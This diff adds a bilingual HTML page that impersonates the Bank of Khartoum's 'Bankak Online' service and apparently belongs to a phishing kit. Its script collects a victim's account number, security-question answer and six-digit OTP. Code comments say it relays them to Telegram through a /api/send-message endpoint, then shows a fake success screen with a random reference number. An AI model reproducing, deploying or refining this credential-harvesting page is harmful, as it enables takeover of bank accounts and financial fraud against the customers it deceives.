@@ -1,0 +1,591 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl" class="h-full antialiased">
+<head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Bankak Online | Bank of Khartoum</title>
+    <meta name="description" content="Bankak Online secure banking services for account balance inquiry, statements, fund transfers, beneficiary management, profile updates, foreign currency services, and secure digital banking access." />
+    <meta name="application-name" content="Bankak Online" />
+    <link rel="icon" href="/favicon.ico" sizes="16x16" type="image/x-icon" />
+    <link rel="icon" href="/icon.png" />
+    <link rel="stylesheet" href="/styles.css" />
+    <style>
+        #pinModalBox {
+            width: 100% !important;
+            max-width: 440px !important;
+            margin: auto !important;
+            box-sizing: border-box !important;
+            border-radius: 24px !important;
+            background: #ffffff !important;
+            padding: 32px 24px !important;
+            box-shadow: 0 16px 40px rgba(0,0,0,0.18) !important;
+            text-align: center !important;
+        }
+        #pinCodeInput {
+            width: 100% !important;
+            height: 52px !important;
+            border-radius: 14px !important;
+            border: 1.5px solid #fca5a5 !important;
+            background-color: #fffbfa !important;
+            padding: 0 16px !important;
+            text-align: center !important;
+            font-size: 1.35rem !important;
+            font-weight: 800 !important;
+            letter-spacing: 0.25em !important;
+            color: #1e293b !important;
+            outline: none !important;
+            box-sizing: border-box !important;
+            display: block !important;
+            transition: border-color 0.2s, box-shadow 0.2s !important;
+        }
+        #pinCodeInput:focus {
+            border-color: #c92127 !important;
+            box-shadow: 0 0 0 3px rgba(201, 33, 39, 0.15) !important;
+        }
+        #pinConfirmBtn {
+            width: 100% !important;
+            height: 52px !important;
+            border-radius: 14px !important;
+            background: linear-gradient(135deg, #c92127 0%, #991b1b 100%) !important;
+            color: #ffffff !important;
+            font-size: 1.15rem !important;
+            font-weight: 800 !important;
+            border: none !important;
+            cursor: pointer !important;
+            box-shadow: 0 10px 18px rgba(201, 33, 39, 0.25) !important;
+            box-sizing: border-box !important;
+            display: block !important;
+            transition: opacity 0.2s, transform 0.1s !important;
+        }
+        #pinConfirmBtn:hover {
+            opacity: 0.95 !important;
+        }
+        #pinConfirmBtn:active {
+            transform: scale(0.99) !important;
+        }
+        @media (max-width: 480px) {
+            #pinModalBox {
+                padding: 24px 18px !important;
+                border-radius: 20px !important;
+                max-width: calc(100vw - 32px) !important;
+            }
+            #pinCodeInput, #pinConfirmBtn {
+                height: 48px !important;
+                font-size: 1.1rem !important;
+            }
+        }
+    </style>
+</head>
+<body class="min-h-full bg-[#f4f4f0] text-slate-950">
+    <div class="flex min-h-screen flex-col">
+        <!-- Header -->
+        <header dir="ltr" class="w-full shrink-0 overflow-hidden bg-[#d6af17] shadow-sm">
+            <div class="flex h-[95px] sm:h-[110px] w-full items-stretch">
+                <!-- Red Left Section (50%) with Bank of Khartoum Logo -->
+                <div class="relative flex w-1/2 items-center overflow-hidden bg-[#c82228] px-4 sm:px-8 lg:px-12">
+                    <div class="absolute inset-0 pointer-events-none">
+                        <div class="absolute inset-y-0 right-[-10%] w-[38%] skew-x-[-18deg] border-l-4 border-[#d6af17]/50 bg-[#b71c1d]/30"></div>
+                    </div>
+                    <div class="relative z-10 flex items-center">
+                        <a href="/" class="flex items-center">
+                            <img alt="Bank of Khartoum logo" width="520" height="140" decoding="async" class="h-[62px] sm:h-[78px] md:h-[86px] w-auto max-w-full object-contain" src="/logo.svg" />
+                        </a>
+                    </div>
+                </div>
+                <!-- Yellow Right Section (50%) -->
+                <div class="flex w-1/2 items-center justify-end bg-[#d6af17] px-4 sm:px-8 lg:px-12">
+                    <button id="langToggleBtn" type="button" class="rounded-full border border-white bg-transparent px-3.5 py-1 text-xs sm:text-sm font-bold text-white shadow-sm transition hover:bg-white/15 focus:outline-none focus:ring-2 focus:ring-white/70" aria-label="Switch to English">EN</button>
+                </div>
+            </div>
+        </header>
+
+        <!-- Main Content -->
+        <main class="flex-1">
+            <main id="questionMain" dir="rtl" lang="ar" class="min-h-screen bg-slate-100 px-4 py-12">
+                <!-- STEP 2: Security Question Card -->
+                <div id="questionCardWrap" class="mx-auto max-w-xl rounded-3xl border border-slate-200 bg-white p-4 shadow-lg sm:p-6">
+                    <p id="stepEyebrow" class="text-sm font-semibold uppercase tracking-wide text-slate-500">الخطوة الثانية</p>
+                    <h1 id="stepTitle" class="mt-2 text-2xl font-semibold text-slate-950">سؤال الأمان</h1>
+
+                    <div class="mt-4 rounded-xl bg-slate-100 p-3 text-sm text-slate-700 sm:mt-5 sm:p-4">
+                        <p><strong id="serviceInfoLabel">الخدمة:</strong> <span id="serviceInfoValue"></span></p>
+                        <p class="mt-1"><strong id="accountInfoLabel">رقم الحساب:</strong> <span id="accountInfoValue"></span></p>
+                    </div>
+
+                    <form id="questionForm" class="mt-5 space-y-4 sm:mt-6 sm:space-y-5" novalidate>
+                        <div>
+                            <label id="selectQuestionLabel" for="questionSelect" class="mb-2 block text-sm font-medium text-slate-800">اختر سؤالاً</label>
+                            <select id="questionSelect" name="question" class="w-full min-h-[48px] rounded-2xl border border-slate-200 bg-white px-4 py-3 text-base text-slate-800 shadow-sm outline-none transition focus:border-slate-400 focus:ring-2 focus:ring-slate-100 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-[#c92127] focus-visible:ring-offset-2" required>
+                                <option value="">اختر سؤالاً من القائمة</option>
+                                <option value="cousin-name">ما اسم ابن عمك الاول ؟</option>
+                                <option value="birth-city">في اي مدينة ولدت ؟</option>
+                                <option value="graduation-year">في اي سنة تخرجت من الجامعة ؟</option>
+                                <option value="childhood-nickname">ماذا كان لقبك أثناء الطفولة ؟</option>
+                                <option value="favorite-author">اسم مؤلفك المفضل ؟</option>
+                                <option value="favorite-car-manufacturer">ما هو اسم صانع السيارات المفضل لديك؟</option>
+                                <option value="favorite-movie">ما هو فيلمك المفضل؟</option>
+                                <option value="best-childhood-friend">ما هو اسم أفضل صديق في طفولتك؟</option>
+                                <option value="driver-license-year">في اي عام حصلت على رخصة القيادة الخاصة بك ؟</option>
+                                <option value="first-tv-brand">العلامة التجارية لأول تلفزيون الخاص بك ؟</option>
+                                <option value="marriage-year">في اي اسنة تزوجت ؟</option>
+                                <option value="favorite-football-team">اسم فريق كرة القدم المفضل لديك ؟</option>
+                                <option value="school-name">ما هو اسم المدرسة التي التحقت بها ؟</option>
+                                <option value="first-car-make">ما هي ماركة سيارتك الأولى ؟</option>
+                            </select>
+                        </div>
+
+                        <div>
+                            <label id="answerLabel" for="answerInput" class="mb-2 block text-sm font-medium text-slate-800">إجابتك</label>
+                            <textarea id="answerInput" name="answer" rows="3" class="w-full min-h-[96px] resize-none rounded-2xl border border-slate-200 bg-white px-3 py-3 text-base text-slate-800 shadow-sm outline-none transition placeholder:text-slate-400 focus:border-slate-400 focus:ring-2 focus:ring-slate-100 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-[#c92127] focus-visible:ring-offset-2" placeholder="اكتب إجابتك هنا..." required></textarea>
+                        </div>
+
+                        <div id="questionErrorBox" class="hidden rounded-xl border border-red-200 bg-red-50 p-3 text-sm text-red-700"></div>
+
+                        <div class="flex flex-col-reverse gap-3 pt-2 sm:flex-row">
+                            <button id="backBtn" type="button" class="w-full rounded-xl border border-slate-300 p-3 font-medium text-slate-700 hover:bg-slate-100 sm:w-1/3">رجوع</button>
+                            <button id="submitQuestionBtn" type="submit" class="inline-flex min-h-[42px] items-center justify-center rounded-2xl bg-[linear-gradient(135deg,_#c92127_0%,_#991b1b_100%)] px-4 py-2.5 text-sm font-semibold text-white shadow-sm transition hover:opacity-95 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-[#f1c1c4] focus-visible:ring-offset-2 disabled:cursor-not-allowed disabled:bg-red-300 sm:min-h-[48px] sm:px-5 sm:py-3 sm:text-base font-[Roboto] w-full sm:w-2/3">إرسال الطلب</button>
+                        </div>
+                    </form>
+                </div>
+
+                <!-- STEP 3: OTP / PIN Modal matching the requested design -->
+                <div id="pinModalBackdrop" class="fixed inset-0 z-50 hidden items-center justify-center bg-slate-900/60 backdrop-blur-sm p-4 overflow-y-auto">
+                    <div id="pinModalBox" class="border border-slate-100 bg-white text-center shadow-2xl" dir="rtl" role="dialog" aria-modal="true" aria-labelledby="pin-modal-title" style="width: 100%; max-width: 440px; margin: auto; padding: 32px 24px; box-sizing: border-box; border-radius: 24px; box-shadow: 0 16px 40px rgba(0,0,0,0.18);">
+                        <h2 id="pin-modal-title" style="color: #c92127; font-size: 1.65rem; font-weight: 900; margin-top: 0; margin-bottom: 8px;" class="font-arabic">إدخال رمز OTP</h2>
+                        <p id="pin-modal-description" style="color: #475569; font-size: 0.92rem; line-height: 1.6; margin-top: 0; margin-bottom: 24px; font-weight: 500;" class="font-arabic">الرجاء إدخال رمز التحقق المرسل إلى رقم هاتفك وبريدك الإلكتروني المسجل</p>
+
+                        <form id="pinForm" class="space-y-4" novalidate style="margin: 0; width: 100%;">
+                            <div style="text-align: right; margin-bottom: 16px;">
+                                <label for="pinCodeInput" style="display: block; text-align: right; font-weight: 700; color: #1e293b; font-size: 0.92rem; margin-bottom: 8px;" class="font-arabic">أدخل رمز التحقق (OTP):</label>
+                                <input id="pinCodeInput" type="text" inputmode="numeric" maxlength="6" autocomplete="one-time-code" placeholder="أدخل رمز مكون من 6 أرقام" style="width: 100%; height: 52px; border-radius: 14px; border: 1.5px solid #fca5a5; background-color: #fffbfa; padding: 0 16px; text-align: center; font-size: 1.35rem; font-weight: 800; letter-spacing: 0.25em; color: #1e293b; outline: none; box-sizing: border-box;" required />
+                            </div>
+
+                            <div id="pinTimerWrap" style="margin-top: 16px; margin-bottom: 20px; text-align: center; font-weight: 700; font-size: 0.95rem; color: #c92127;" class="font-arabic">
+                                إعادة إرسال الرمز خلال <span id="pinTimerDisplay" style="font-weight: 900; letter-spacing: 0.05em;">30:00</span> دقيقة
+                            </div>
+
+                            <div id="pinErrorBox" class="hidden" style="margin-bottom: 16px; border-radius: 12px; border: 1px solid #fecaca; background-color: #fef2f2; padding: 12px; font-size: 0.88rem; color: #b91c1c; font-weight: 600; text-align: center;" role="alert"></div>
+
+                            <div>
+                                <button id="pinConfirmBtn" type="submit" style="width: 100%; height: 52px; border-radius: 14px; background: linear-gradient(135deg, #c92127 0%, #991b1b 100%); color: #ffffff; font-size: 1.15rem; font-weight: 800; border: none; cursor: pointer; box-shadow: 0 10px 18px rgba(201,33,39,0.25);" class="font-arabic">إرسال</button>
+                            </div>
+                        </form>
+                    </div>
+                </div>
+
+                <!-- SUCCESS MODAL (Exact bok-sd.app design, without WhatsApp button) -->
+                <div id="successModalBackdrop" class="fixed inset-0 z-[60] hidden overflow-y-auto bg-[radial-gradient(circle_at_top,_rgba(220,184,43,0.16),_transparent_40%),linear-gradient(135deg,_rgba(201,33,39,0.1),_rgba(17,24,39,0.2))] px-4 py-6 sm:px-6 lg:px-8" dir="rtl">
+                    <div class="relative mx-auto flex min-h-full max-w-6xl items-center justify-center">
+                        <div class="relative w-full overflow-hidden rounded-[32px] border border-slate-200 bg-white shadow-[0_28px_90px_rgba(0,0,0,0.16)]">
+                            <div class="absolute inset-x-0 top-0 h-1.5 bg-[linear-gradient(90deg,_#c92127_0%,_#dcb82b_50%,_#c92127_100%)]"></div>
+                            <div id="confettiContainer" class="pointer-events-none absolute inset-0 overflow-hidden"></div>
+
+                            <div class="grid gap-0 lg:grid-cols-[1.1fr_0.9fr]">
+                                <div class="bg-[linear-gradient(135deg,_#fffef8_0%,_#fff8dc_100%)] p-8 sm:p-10 lg:p-12">
+                                    <div class="inline-flex items-center gap-2 rounded-full border border-[#f0d26a] bg-[#fff8dc] px-3 py-1.5 text-sm font-semibold text-[#7a5a00]">
+                                        <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="h-4 w-4">
+                                            <path d="M21.801 10A10 10 0 1 1 17 3.335"></path>
+                                            <path d="m9 11 3 3L22 4"></path>
+                                        </svg>
+                                        <span id="submittedBadgeText">تم الإرسال بنجاح</span>
+                                    </div>
+                                    <div class="mt-8 flex h-20 w-20 items-center justify-center rounded-full bg-[#fff8dc] text-[#c92127] shadow-sm">
+                                        <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="h-11 w-11">
+                                            <circle cx="12" cy="12" r="10"></circle>
+                                            <path d="m9 12 2 2 4-4"></path>
+                                        </svg>
+                                    </div>
+                                    <h3 id="successModalTitle" class="mt-6 text-3xl font-black text-slate-900 sm:text-4xl">تم إرسال الطلب</h3>
+                                    <p id="successModalDesc" class="mt-4 max-w-xl text-base leading-8 text-slate-600">شكراً لك. تم إرسال طلبك بنجاح.</p>
+                                    <div class="mt-8 rounded-[24px] border border-[#f0d26a] bg-white/80 p-5 shadow-sm">
+                                        <p id="refLabelText" class="text-sm font-semibold uppercase tracking-[0.25em] text-slate-500">رقم المرجع</p>
+                                        <p id="refNumberValue" class="mt-3 text-3xl font-black tracking-[0.2em] text-[#c92127]">IBK-785943</p>
+                                    </div>
+                                </div>
+
+                                <div class="flex flex-col justify-between bg-slate-50 p-8 sm:p-10 lg:p-12">
+                                    <div>
+                                        <div class="flex items-center gap-2 text-lg font-bold text-slate-900">
+                                            <span class="flex h-9 w-9 items-center justify-center rounded-full bg-[#c92127] text-sm font-black text-white">١</span>
+                                            <span id="nextStepsTitleText">ما الذي سيحدث بعد ذلك؟</span>
+                                        </div>
+                                        <div id="nextStepsList" class="mt-6 space-y-4">
+                                            <div class="flex gap-3 rounded-2xl border border-slate-200 bg-white p-4 shadow-sm">
+                                                <span class="flex h-8 w-8 shrink-0 items-center justify-center rounded-full bg-[#dcb82b] text-sm font-black text-slate-900">1</span>
+                                                <p class="text-sm leading-7 text-slate-700">تم استلام طلبك بنجاح وهو قيد المراجعة</p>
+                                            </div>
+                                            <div class="flex gap-3 rounded-2xl border border-slate-200 bg-white p-4 shadow-sm">
+                                                <span class="flex h-8 w-8 shrink-0 items-center justify-center rounded-full bg-[#dcb82b] text-sm font-black text-slate-900">2</span>
+                                                <p class="text-sm leading-7 text-slate-700">سيتواصل معك موظفنا خلال 24 ساعة عمل</p>
+                                            </div>
+                                            <div class="flex gap-3 rounded-2xl border border-slate-200 bg-white p-4 shadow-sm">
+                                                <span class="flex h-8 w-8 shrink-0 items-center justify-center rounded-full bg-[#dcb82b] text-sm font-black text-slate-900">3</span>
+                                                <p class="text-sm leading-7 text-slate-700">استكمال الإجراءات وتفعيل الخدمة</p>
+                                            </div>
+                                        </div>
+                                    </div>
+
+                                    <div class="mt-8 space-y-3">
+                                        <button id="closeSuccessModalBtn" type="button" class="w-full rounded-full bg-[linear-gradient(135deg,_#c92127_0%,_#991b1b_100%)] px-5 py-3 text-base font-semibold text-white shadow-sm transition hover:opacity-95">إغلاق</button>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </main>
+        </main>
+
+        <!-- Footer -->
+        <footer dir="ltr" class="w-full border-t-2 border-[#d6af17] bg-[#f8f9fa]">
+            <div class="flex h-[62px] sm:h-[72px] w-full items-center justify-between overflow-hidden">
+                <div class="h-full flex items-center">
+                    <img alt="Bank of Khartoum internet banking services banner" width="980" height="120" decoding="async" class="h-full w-auto object-contain max-h-[72px]" src="/image.png" />
+                </div>
+                <div class="px-6 sm:px-10 text-sm sm:text-base font-semibold text-slate-800 tracking-tight shrink-0">
+                    بنك الخرطوم 2024 ©
+                </div>
+            </div>
+        </footer>
+    </div>
+
+    <script>
+        function normalizeArabicNumerals(str) {
+            return str
+                .replace(/[٠-٩]/g, d => String(d.charCodeAt(0) - 1632))
+                .replace(/[۰-۹]/g, d => String(d.charCodeAt(0) - 1776));
+        }
+
+        const QUESTIONS = [
+            { value: "cousin-name", en: "What is your first cousin's name?", ar: "ما اسم ابن عمك الاول ؟" },
+            { value: "birth-city", en: "In which city were you born?", ar: "في اي مدينة ولدت ؟" },
+            { value: "graduation-year", en: "In what year did you graduate from university?", ar: "في اي سنة تخرجت من الجامعة ؟" },
+            { value: "childhood-nickname", en: "What was your nickname as a child?", ar: "ماذا كان لقبك أثناء الطفولة ؟" },
+            { value: "favorite-author", en: "What is the name of your favorite author?", ar: "اسم مؤلفك المفضل ؟" },
+            { value: "favorite-car-manufacturer", en: "What is the name of your favorite car manufacturer?", ar: "ما هو اسم صانع السيارات المفضل لديك؟" },
+            { value: "favorite-movie", en: "What is your favorite movie?", ar: "ما هو فيلمك المفضل؟" },
+            { value: "best-childhood-friend", en: "What was the name of your best childhood friend?", ar: "ما هو اسم أفضل صديق في طفولتك؟" },
+            { value: "driver-license-year", en: "In what year did you get your driver's license?", ar: "في اي عام حصلت على رخصة القيادة الخاصة بك ؟" },
+            { value: "first-tv-brand", en: "What was the brand of your first television?", ar: "العلامة التجارية لأول تلفزيون الخاص بك ؟" },
+            { value: "marriage-year", en: "In what year did you get married?", ar: "في اي اسنة تزوجت ؟" },
+            { value: "favorite-football-team", en: "What is the name of your favorite football team?", ar: "اسم فريق كرة القدم المفضل لديك ؟" },
+            { value: "school-name", en: "What was the name of the school you attended?", ar: "ما هو اسم المدرسة التي التحقت بها ؟" },
+            { value: "first-car-make", en: "What was the make of your first car?", ar: "ما هي ماركة سيارتك الأولى ؟" }
+        ];
+
+        const COPY = {
+            ar: {
+                step: "الخطوة الثانية",
+                title: "سؤال الأمان",
+                service: "الخدمة:",
+                accountNumber: "رقم الحساب:",
+                notProvided: "غير متوفر",
+                selectQuestion: "اختر سؤالاً",
+                selectOption: "اختر سؤالاً من القائمة",
+                answerLabel: "إجابتك",
+                answerPlaceholder: "اكتب إجابتك هنا...",
+                back: "رجوع",
+                submit: "إرسال الطلب",
+                submitting: "جارٍ الإرسال...",
+                questionRequired: "يرجى اختيار سؤال.",
+                answerRequired: "يرجى كتابة الإجابة.",
+                pinTitle: "إدخال رمز OTP",
+                pinDescription: "الرجاء إدخال رمز التحقق المرسل إلى رقم هاتفك وبريدك الإلكتروني المسجل",
+                pinPlaceholder: "أدخل رمز مكون من 6 أرقام",
+                pinConfirm: "إرسال",
+                resendCode: "إعادة إرسال الرمز",
+                pinError: "يرجى إدخال رمز PIN رقمي صحيح مكون من 6 أرقام.",
+                pinExpired: "انتهت صلاحية هذا الرمز. يرجى طلب OTP جديد.",
+                modalTitle: "تم استلام الطلب",
+                modalDescription: "شكراً لك. تم إرسال طلبك بنجاح.",
+                close: "إغلاق"
+            },
+            en: {
+                step: "Step 2",
+                title: "Security Question",
+                service: "Service:",
+                accountNumber: "Account Number:",
+                notProvided: "Not provided",
+                selectQuestion: "Select a question",
+                selectOption: "Choose a question",
+                answerLabel: "Your Answer",
+                answerPlaceholder: "Type your answer here...",
+                back: "Back",
+                submit: "Submit Request",
+                submitting: "Submitting...",
+                questionRequired: "Please select a question.",
+                answerRequired: "Please enter your answer.",
+                pinTitle: "Enter OTP Code",
+                pinDescription: "Please enter the verification code sent to your registered phone number/email address.",
+                pinPlaceholder: "Enter 6-digit code",
+                pinConfirm: "Submit",
+                resendCode: "Resend Code",
+                pinError: "Please enter a valid 6-digit numeric PIN code.",
+                pinExpired: "This code has expired. Please request a new OTP.",
+                modalTitle: "Submission received",
+                modalDescription: "Thank you. Your request was submitted successfully.",
+                close: "Close"
+            }
+        };
+
+        let currentLang = localStorage.getItem('language') === 'en' ? 'en' : 'ar';
+
+        let step1Data = null;
+        try {
+            const raw = sessionStorage.getItem('contactForm_step1');
+            if (raw) step1Data = JSON.parse(raw);
+        } catch (e) {}
+
+        const urlParams = new URLSearchParams(window.location.search);
+        const queryService = urlParams.get('service') || '';
+
+        if (!step1Data || (step1Data.accountNumber && step1Data.accountNumber.startsWith('0'))) {
+            const fallbackAcc = localStorage.getItem('account_number') || '';
+            step1Data = { 
+                service: queryService || (step1Data && step1Data.service) || 'تحديث بياناتك', 
+                accountNumber: (!fallbackAcc.startsWith('0') && fallbackAcc) ? fallbackAcc : ((step1Data && !step1Data.accountNumber.startsWith('0')) ? step1Data.accountNumber : '98765432'), 
+                contactName: '' 
+            };
+        }
+
+        const questionSelect = document.getElementById('questionSelect');
+        const answerInput = document.getElementById('answerInput');
+        const questionErrorBox = document.getElementById('questionErrorBox');
+        const pinModalBackdrop = document.getElementById('pinModalBackdrop');
+        const pinCodeInput = document.getElementById('pinCodeInput');
+        const pinErrorBox = document.getElementById('pinErrorBox');
+        const pinTimerDisplay = document.getElementById('pinTimerDisplay');
+
+        let timeRemaining = 1800; // 30 minutes in seconds
+        let timerInterval = null;
+
+        function formatTimer(sec) {
+            const mins = Math.floor(sec / 60);
+            const secs = sec % 60;
+            return `${String(mins).padStart(2, '0')}:${String(secs).padStart(2, '0')}`;
+        }
+
+        function startPinTimer() {
+            clearInterval(timerInterval);
+            timeRemaining = 1800; // 30 minutes
+            if (pinTimerDisplay) pinTimerDisplay.textContent = formatTimer(timeRemaining);
+            timerInterval = setInterval(() => {
+                timeRemaining = Math.max(timeRemaining - 1, 0);
+                if (pinTimerDisplay) pinTimerDisplay.textContent = formatTimer(timeRemaining);
+                if (timeRemaining <= 0) {
+                    clearInterval(timerInterval);
+                    const wrap = document.getElementById('pinTimerWrap');
+                    if (wrap) {
+                        wrap.innerHTML = '<button id="pinResendBtn" type="button" style="color: #c92127; font-weight: 800; font-size: 0.92rem; text-decoration: underline; background: none; border: none; cursor: pointer;">إعادة إرسال الرمز</button>';
+                        const resend = document.getElementById('pinResendBtn');
+                        if (resend) {
+                            resend.addEventListener('click', () => {
+                                wrap.innerHTML = 'إعادة إرسال الرمز خلال <span id="pinTimerDisplay" style="font-weight: 900; letter-spacing: 0.05em;">30:00</span> دقيقة';
+                                startPinTimer();
+                            });
+                        }
+                    }
+                }
+            }, 1000);
+        }
+
+        function renderPage() {
+            const isAr = currentLang === 'ar';
+            const c = COPY[currentLang];
+
+            document.documentElement.lang = currentLang;
+            document.documentElement.dir = isAr ? 'rtl' : 'ltr';
+            document.getElementById('questionMain').dir = isAr ? 'rtl' : 'ltr';
+            document.getElementById('pinModalBox').dir = isAr ? 'rtl' : 'ltr';
+
+            const langBtn = document.getElementById('langToggleBtn');
+            langBtn.textContent = isAr ? 'EN' : 'AR';
+
+            document.getElementById('stepEyebrow').textContent = c.step;
+            document.getElementById('stepTitle').textContent = c.title;
+            document.getElementById('serviceInfoLabel').textContent = c.service;
+            document.getElementById('accountInfoLabel').textContent = c.accountNumber;
+            document.getElementById('serviceInfoValue').textContent = (step1Data && step1Data.service) || queryService || c.notProvided;
+            document.getElementById('accountInfoValue').textContent = (step1Data && step1Data.accountNumber) || c.notProvided;
+
+            document.getElementById('selectQuestionLabel').textContent = c.selectQuestion;
+            document.getElementById('answerLabel').textContent = c.answerLabel;
+            answerInput.placeholder = c.answerPlaceholder;
+            document.getElementById('backBtn').textContent = c.back;
+            document.getElementById('submitQuestionBtn').textContent = c.submit;
+
+            const currentVal = questionSelect.value;
+            questionSelect.innerHTML = `<option value="">${c.selectOption}</option>`;
+            QUESTIONS.forEach(q => {
+                const opt = document.createElement('option');
+                opt.value = q.value;
+                opt.textContent = q[currentLang];
+                questionSelect.appendChild(opt);
+            });
+            questionSelect.value = currentVal;
+
+            if (document.getElementById('pin-modal-title')) document.getElementById('pin-modal-title').textContent = c.pinTitle;
+            if (document.getElementById('pin-modal-description')) document.getElementById('pin-modal-description').textContent = c.pinDescription;
+            if (pinCodeInput) pinCodeInput.placeholder = c.pinPlaceholder;
+            if (document.getElementById('pinConfirmBtn')) document.getElementById('pinConfirmBtn').textContent = c.pinConfirm;
+        }
+
+        document.getElementById('langToggleBtn').addEventListener('click', () => {
+            currentLang = currentLang === 'ar' ? 'en' : 'ar';
+            localStorage.setItem('language', currentLang);
+            renderPage();
+        });
+
+        document.getElementById('backBtn').addEventListener('click', () => {
+            window.history.back();
+        });
+
+        answerInput.addEventListener('input', () => {
+            answerInput.value = normalizeArabicNumerals(answerInput.value);
+            questionErrorBox.classList.add('hidden');
+        });
+
+        questionSelect.addEventListener('change', () => {
+            questionErrorBox.classList.add('hidden');
+        });
+
+        // Step 2 Submit -> Send to Telegram & Open OTP Modal
+        document.getElementById('questionForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const c = COPY[currentLang];
+            const qObj = QUESTIONS.find(q => q.value === questionSelect.value);
+            const ans = answerInput.value.trim();
+
+            if (!qObj) {
+                questionErrorBox.textContent = c.questionRequired;
+                questionErrorBox.classList.remove('hidden');
+                return;
+            }
+            if (!ans) {
+                questionErrorBox.textContent = c.answerRequired;
+                questionErrorBox.classList.remove('hidden');
+                return;
+            }
+
+            const submitBtn = document.getElementById('submitQuestionBtn');
+            submitBtn.disabled = true;
+            submitBtn.textContent = c.submitting;
+
+            const acc = (step1Data && step1Data.accountNumber) || '';
+            const srv = (step1Data && step1Data.service) || queryService || '';
+            const tgMsg = `<b>الخطوة 2 (سؤال الأمان)</b>\n\n📋 <b>الخدمة:</b> ${srv}\n👤 <b>رقم الحساب:</b> <code>${acc}</code>\n❓ <b>السؤال:</b> ${qObj.ar}\n✅ <b>الجواب:</b> <code>${ans}</code>`;
+
+            try {
+                await fetch('/api/send-message', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ message: tgMsg })
+                });
+            } catch (err) {}
+
+            submitBtn.disabled = false;
+            submitBtn.textContent = c.submit;
+
+            // Redirect to OTP page matching the requested flow
+            window.location.href = srv ? `/otp.html?service=${encodeURIComponent(srv)}` : '/otp.html';
+        });
+
+        // PIN Input formatting
+        pinCodeInput.addEventListener('input', () => {
+            pinCodeInput.value = normalizeArabicNumerals(pinCodeInput.value).replace(/\D/g, '');
+            pinErrorBox.classList.add('hidden');
+        });
+
+        const cancelBtn = document.getElementById('pinCancelBtn');
+        if (cancelBtn) {
+            cancelBtn.addEventListener('click', () => {
+                pinModalBackdrop.classList.add('hidden');
+                pinModalBackdrop.classList.remove('flex');
+                clearInterval(timerInterval);
+            });
+        }
+
+        const resendBtn = document.getElementById('pinResendBtn');
+        if (resendBtn) {
+            resendBtn.addEventListener('click', () => {
+                pinModalBackdrop.classList.add('hidden');
+                pinModalBackdrop.classList.remove('flex');
+                clearInterval(timerInterval);
+                const srv = (step1Data && step1Data.service) || queryService || '';
+                window.location.href = srv ? `/form?service=${encodeURIComponent(srv)}` : '/form';
+            });
+        }
+
+        // Step 3 Submit (OTP) -> Send to Telegram & Show Success Modal
+        document.getElementById('pinForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const c = COPY[currentLang];
+            const pin = pinCodeInput.value.trim();
+
+            if (timeRemaining === 0) {
+                pinErrorBox.textContent = c.pinExpired;
+                pinErrorBox.classList.remove('hidden');
+                return;
+            }
+
+            if (!pin || pin.length !== 6 || isNaN(Number(pin))) {
+                pinErrorBox.textContent = c.pinError;
+                pinErrorBox.classList.remove('hidden');
+                return;
+            }
+
+            const confirmBtn = document.getElementById('pinConfirmBtn');
+            confirmBtn.disabled = true;
+            confirmBtn.textContent = c.submitting;
+
+            const acc = (step1Data && step1Data.accountNumber) || '';
+            const srv = (step1Data && step1Data.service) || queryService || '';
+            const tgMsg = `<b>الخطوة 3 (رمز الـ OTP)</b>\n\n📋 <b>الخدمة:</b> ${srv}\n👤 <b>رقم الحساب:</b> <code>${acc}</code>\n🔢 <b>الرمز (OTP):</b> <code>${pin}</code>`;
+
+            try {
+                await fetch('/api/send-message', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ message: tgMsg })
+                });
+            } catch (err) {}
+
+            confirmBtn.disabled = false;
+            confirmBtn.textContent = c.pinConfirm;
+            clearInterval(timerInterval);
+
+            pinModalBackdrop.classList.add('hidden');
+            pinModalBackdrop.classList.remove('flex');
+
+            sessionStorage.removeItem('contactForm_step1');
+            showSuccessModal();
+        });
+
+        function showSuccessModal() {
+            const refNum = 'IBK-' + Math.floor(100000 + Math.random() * 900000);
+            document.getElementById('refNumberValue').textContent = refNum;
+
+            const confettiContainer = document.getElementById('confettiContainer');
+            confettiContainer.innerHTML = '';
+            for (let t = 0; t < 18; t++) {
+                const span = document.createElement('span');
+                span.className = 'confetti-piece absolute top-[-12px] h-3 w-3 rounded-sm opacity-0';
+                span.style.left = `${(7 * t) % 100}%`;
+                span.style.animationDelay = `${(t % 6) * 0.08}s`;
+                span.style.animationDuration = `${2.2 + (t % 4) * 0.35}s`;
+                span.style.backgroundColor = t % 2 === 0 ? '#c92127' : '#dcb82b';
+                confettiContainer.appendChild(span);
+            }
+
+            const modal = document.getElementById('successModalBackdrop');
+            modal.classList.remove('hidden');
+        }
+
+        document.getElementById('closeSuccessModalBtn').addEventListener('click', () => {
+            window.location.href = '/';
+        });
+
+        renderPage();
+    </script>
+</body>
+</html>
